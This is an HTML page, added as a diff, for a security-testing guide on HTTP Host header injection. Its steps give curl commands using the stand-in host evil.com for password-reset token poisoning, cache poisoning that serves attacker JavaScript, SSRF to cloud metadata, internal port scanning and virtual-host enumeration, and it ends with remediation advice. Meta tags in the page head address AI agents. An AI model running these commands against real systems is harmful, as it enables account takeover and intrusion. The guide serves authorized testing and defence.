@@ -1,0 +1,286 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Testing for Host Header Injection | risks.dev</title>
+<meta name="description" content="Test web applications for HTTP Host header injection vulnerabilities to identify password reset poisoning, web cache poisoning, SSRF, and virtual host...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/testing-for-host-header-injection">
+<meta property="og:title" content="Testing for Host Header Injection | risks.dev">
+<meta property="og:description" content="Test web applications for HTTP Host header injection vulnerabilities to identify password reset poisoning, web cache poisoning, SSRF, and virtual host...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/testing-for-host-header-injection">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/web-application-security">Web application security</a></nav>
+<h1>Testing for Host Header Injection</h1>
+<p class="lead">Test web applications for HTTP Host header injection vulnerabilities to identify password reset poisoning, web cache poisoning, SSRF, and virtual host routing manipulation risks.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-key-concepts">Key Concepts</a></li><li><a href="#s-tools-systems">Tools &amp; Systems</a></li><li><a href="#s-common-scenarios">Common Scenarios</a></li><li><a href="#s-output-format">Output Format</a></li></ul></details>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>When testing password reset functionality for token theft via host manipulation</li>
+<li>During assessment of web caching behavior influenced by Host header values</li>
+<li>When testing virtual host routing and server-side request processing</li>
+<li>During penetration testing of applications behind reverse proxies or load balancers</li>
+<li>When evaluating SSRF potential through Host header manipulation</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Burp Suite for intercepting and modifying Host headers</li>
+<li>Understanding of HTTP Host header role in virtual hosting and routing</li>
+<li>Knowledge of alternative host headers (X-Forwarded-Host, X-Host, X-Original-URL)</li>
+<li>Access to an attacker-controlled domain for receiving poisoned requests</li>
+<li>Burp Collaborator or interact.sh for out-of-band detection</li>
+<li>Multiple test accounts for password reset testing</li>
+</ul>
+<blockquote>
+<p><strong>Legal Notice:</strong> This skill is for authorized security testing and educational purposes only. Unauthorized use against systems you do not own or have written permission to test is illegal and may violate computer fraud laws.</p>
+</blockquote>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-test-basic-host-header-injection">Step 1 — Test Basic Host Header Injection</h3>
+<pre tabindex="0"><code># Supply arbitrary Host header
+curl -H &quot;Host: evil.com&quot; http://target.com/ -v
+# Check if application reflects evil.com in response
+
+# Double Host header
+curl -H &quot;Host: target.com&quot; -H &quot;Host: evil.com&quot; http://target.com/ -v
+
+# Host header with port injection
+curl -H &quot;Host: target.com:evil.com&quot; http://target.com/ -v
+curl -H &quot;Host: target.com:@evil.com&quot; http://target.com/ -v
+
+# Absolute URL with different Host
+curl --request-target &quot;http://target.com/&quot; -H &quot;Host: evil.com&quot; http://target.com/ -v
+
+# Check for different virtual host access
+curl -H &quot;Host: admin.target.com&quot; http://target.com/ -v
+curl -H &quot;Host: internal.target.com&quot; http://target.com/ -v
+curl -H &quot;Host: localhost&quot; http://target.com/ -v</code></pre>
+<h3 id="s-step-2-test-password-reset-poisoning">Step 2 — Test Password Reset Poisoning</h3>
+<pre tabindex="0"><code># Trigger password reset with modified Host header
+# The reset link may use the Host header value in the URL
+curl -X POST http://target.com/forgot-password \
+  -H &quot;Host: evil.com&quot; \
+  -d &quot;email=victim@target.com&quot;
+# If reset email contains: http://evil.com/reset?token=xxx
+# Attacker receives the token when victim clicks the link
+
+# Try X-Forwarded-Host for password reset poisoning
+curl -X POST http://target.com/forgot-password \
+  -H &quot;X-Forwarded-Host: evil.com&quot; \
+  -d &quot;email=victim@target.com&quot;
+
+# Port-based injection in reset URL
+curl -X POST http://target.com/forgot-password \
+  -H &quot;Host: target.com:80@evil.com&quot; \
+  -d &quot;email=victim@target.com&quot;
+
+# Test with various forwarding headers
+for header in &quot;X-Forwarded-Host&quot; &quot;X-Host&quot; &quot;X-Original-URL&quot; &quot;X-Rewrite-URL&quot; &quot;X-Forwarded-Server&quot; &quot;Forwarded&quot;; do
+  curl -X POST http://target.com/forgot-password \
+    -H &quot;$header: evil.com&quot; \
+    -d &quot;email=victim@target.com&quot;
+  echo &quot;Tested: $header&quot;
+done</code></pre>
+<h3 id="s-step-3-test-web-cache-poisoning-via-host-header">Step 3 — Test Web Cache Poisoning via Host Header</h3>
+<pre tabindex="0"><code># If caching layer uses URL (without Host) as cache key:
+# Poison cache with modified Host header
+curl -H &quot;Host: evil.com&quot; http://target.com/ -v
+# If response is cached and contains evil.com links
+# All subsequent users receive poisoned content
+
+# Test with X-Forwarded-Host for cache poisoning
+curl -H &quot;X-Forwarded-Host: evil.com&quot; http://target.com/login -v
+# Check X-Cache header to see if response was cached
+
+# Verify cache poisoning
+curl http://target.com/login -v
+# If response still contains evil.com, cache is poisoned
+
+# Poison JavaScript URLs in cached pages
+curl -H &quot;X-Forwarded-Host: evil.com&quot; http://target.com/
+# If page loads: &lt;script src=&quot;//evil.com/static/app.js&quot;&gt;
+# Attacker serves malicious JavaScript to all users</code></pre>
+<h3 id="s-step-4-test-ssrf-via-host-header">Step 4 — Test SSRF via Host Header</h3>
+<pre tabindex="0"><code># Backend may use Host header to make internal requests
+curl -H &quot;Host: internal-api.target.local&quot; http://target.com/api/proxy
+
+# Access cloud metadata via Host header
+curl -H &quot;Host: 169.254.169.254&quot; http://target.com/
+
+# Internal port scanning
+for port in 80 443 8080 8443 3000 5000 9200; do
+  curl -H &quot;Host: 127.0.0.1:$port&quot; http://target.com/ -o /dev/null -w &quot;%{http_code}&quot; -s
+  echo &quot; - Port $port&quot;
+done
+
+# SSRF via absolute URL
+curl --request-target &quot;http://internal-server/&quot; -H &quot;Host: internal-server&quot; http://target.com/</code></pre>
+<h3 id="s-step-5-test-virtual-host-enumeration">Step 5 — Test Virtual Host Enumeration</h3>
+<pre tabindex="0"><code># Enumerate virtual hosts
+for vhost in admin staging dev test api internal backend; do
+  status=$(curl -H &quot;Host: $vhost.target.com&quot; http://target.com/ -o /dev/null -w &quot;%{http_code}&quot; -s)
+  size=$(curl -H &quot;Host: $vhost.target.com&quot; http://target.com/ -o /dev/null -w &quot;%{size_download}&quot; -s)
+  echo &quot;$vhost.target.com - Status: $status, Size: $size&quot;
+done
+
+# Check default virtual host behavior
+curl -H &quot;Host: nonexistent.target.com&quot; http://target.com/ -v
+# Compare with legitimate host response
+
+# Access internal admin panels via virtual host
+curl -H &quot;Host: admin&quot; http://target.com/
+curl -H &quot;Host: management.internal&quot; http://target.com/</code></pre>
+<h3 id="s-step-6-test-connection-state-attacks">Step 6 — Test Connection-State Attacks</h3>
+<pre tabindex="0"><code># HTTP/1.1 connection reuse attack
+# Send legitimate first request, then inject Host header on subsequent request
+# Use Burp Repeater with &quot;Update Content-Length&quot; and manual Connection: keep-alive
+
+# In Burp Repeater, send grouped request:
+# Request 1 (legitimate):
+# GET / HTTP/1.1
+# Host: target.com
+# Connection: keep-alive
+#
+# Request 2 (injected):
+# GET /admin HTTP/1.1
+# Host: internal.target.com
+
+# Test with HTTP Request Smuggling combined
+# If front-end validates Host but back-end doesn't:
+# Smuggle request with modified Host header</code></pre>
+<h2 id="s-key-concepts">Key Concepts</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Concept</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Host Header</td>
+<td>HTTP header specifying the target virtual host for the request</td>
+</tr>
+<tr>
+<td>Password Reset Poisoning</td>
+<td>Injecting Host to make reset emails contain attacker-controlled URLs</td>
+</tr>
+<tr>
+<td>Cache Poisoning via Host</td>
+<td>Poisoning CDN cache with responses containing attacker-controlled host</td>
+</tr>
+<tr>
+<td>Virtual Host Routing</td>
+<td>Web server using Host header to route requests to different applications</td>
+</tr>
+<tr>
+<td>X-Forwarded-Host</td>
+<td>Alternative header used by proxies that may override Host header</td>
+</tr>
+<tr>
+<td>Connection State Attack</td>
+<td>Exploiting persistent connections to send requests with different Host values</td>
+</tr>
+<tr>
+<td>Server-Side Host Resolution</td>
+<td>Backend code using Host header for URL generation and redirects</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-systems">Tools &amp; Systems</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Purpose</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Burp Suite</td>
+<td>HTTP proxy for Host header manipulation and analysis</td>
+</tr>
+<tr>
+<td>Burp Collaborator</td>
+<td>Out-of-band detection for Host header SSRF</td>
+</tr>
+<tr>
+<td>ffuf</td>
+<td>Virtual host brute-forcing with custom Host headers</td>
+</tr>
+<tr>
+<td>gobuster vhost</td>
+<td>Virtual host enumeration mode</td>
+</tr>
+<tr>
+<td>Nuclei</td>
+<td>Template-based scanning for Host header injection</td>
+</tr>
+<tr>
+<td>param-miner</td>
+<td>Burp extension for discovering unkeyed Host-related headers</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-common-scenarios">Common Scenarios</h2>
+<ol>
+<li><strong>Password Reset Token Theft</strong> — Poison Host header during password reset to make victim click a link pointing to attacker server, leaking reset token</li>
+<li><strong>Web Cache Poisoning</strong> — Inject Host header to cache responses with attacker-controlled JavaScript URLs, achieving stored XSS for all users</li>
+<li><strong>Internal Panel Access</strong> — Enumerate and access internal admin panels through virtual host manipulation</li>
+<li><strong>SSRF to Cloud Metadata</strong> — Use Host header to redirect server-side requests to cloud metadata endpoints</li>
+<li><strong>Routing Bypass</strong> — Bypass access controls by manipulating Host to route requests to unprotected backend instances</li>
+</ol>
+<h2 id="s-output-format">Output Format</h2>
+<pre tabindex="0"><code>## Host Header Injection Report
+- **Target**: http://target.com
+- **Reverse Proxy**: Nginx
+- **Backend**: Apache/PHP
+
+### Findings
+| # | Technique | Header | Impact | Severity |
+|---|-----------|--------|--------|----------|
+| 1 | Password Reset Poisoning | Host: evil.com | Token theft | Critical |
+| 2 | Cache Poisoning | X-Forwarded-Host: evil.com | Stored XSS | High |
+| 3 | Virtual Host Access | Host: admin.target.com | Admin panel exposure | High |
+| 4 | SSRF | Host: 169.254.169.254 | Metadata access | Critical |
+
+### Remediation
+- Validate Host header against a whitelist of expected values
+- Do not use Host header for generating URLs in password reset emails
+- Configure web server to reject requests with unrecognized Host values
+- Set absolute URLs in application configuration instead of deriving from Host</code></pre>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/web-application-security">Web application security</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>testing-for-host-header-injection</code></li>
+<li>MITRE ATT&amp;CK: T1190, T1059.007, T1505.003, T1083, T1055</li>
+<li>NIST CSF: PR.PS-01, ID.RA-01, PR.DS-10, DE.CM-01</li>
+<li>Tools: <a href="/wiki/security-tools#t-burp-suite">Burp Suite</a>, <a href="/wiki/security-tools#t-burp-collaborator">Burp Collaborator</a>, <a href="/wiki/security-tools#t-ffuf">ffuf</a>, <a href="/wiki/security-tools#t-gobuster-vhost">gobuster vhost</a>, <a href="/wiki/security-tools#t-nuclei">Nuclei</a>, <a href="/wiki/security-tools#t-param-miner-2">param-miner</a></li>
+<li><a href="/skills/testing-for-host-header-injection/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/performing-web-cache-poisoning-attack">Performing Web Cache Poisoning Attack</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/performing-web-cache-deception-attack">Performing Web Cache Deception Attack</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-server-side-request-forgery">Exploiting Server-Side Request Forgery</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/performing-blind-ssrf-exploitation">Performing Blind SSRF Exploitation</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/auditing-mcp-servers-for-tool-poisoning">Auditing MCP Servers for Tool Poisoning</a></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
